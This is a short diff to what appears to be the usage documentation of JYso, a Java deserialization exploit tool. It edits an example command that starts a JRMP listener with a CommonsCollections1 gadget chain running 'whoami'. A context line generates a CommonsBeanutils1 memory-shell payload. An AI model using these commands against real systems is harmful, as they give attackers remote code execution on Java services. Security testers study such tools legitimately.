@@ -717,7 +717,7 @@ java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' 
 - RMIBindExploit
 
 ```
-java -cp JYso-[version].jar -y com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
+java -cp JYso-[version].jar com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
 ```
 
 # 普通命令执行
